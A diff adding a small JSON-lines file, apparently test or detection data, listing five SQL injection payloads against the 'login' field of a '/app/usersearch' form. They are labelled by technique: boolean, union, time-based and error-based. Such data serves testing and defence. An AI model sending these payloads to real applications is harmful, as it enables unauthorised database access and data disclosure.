@@ -1,0 +1,5 @@
+{"path": "/app/usersearch", "method": "POST", "location": "body-form", "param": "login", "raw": "admin' OR '1'='1", "decoded": "admin' OR '1'='1", "family": "boolean"}
+{"path": "/app/usersearch", "method": "POST", "location": "body-form", "param": "login", "raw": "admin' AND 1=2-- ", "decoded": "admin' AND 1=2-- ", "family": "boolean"}
+{"path": "/app/usersearch", "method": "POST", "location": "body-form", "param": "login", "raw": "admin' UNION SELECT 1,2-- ", "decoded": "admin' UNION SELECT 1,2-- ", "family": "union"}
+{"path": "/app/usersearch", "method": "POST", "location": "body-form", "param": "login", "raw": "admin' AND SLEEP(2)-- ", "decoded": "admin' AND SLEEP(2)-- ", "family": "time"}
+{"path": "/app/usersearch", "method": "POST", "location": "body-form", "param": "login", "raw": "admin' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "admin' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
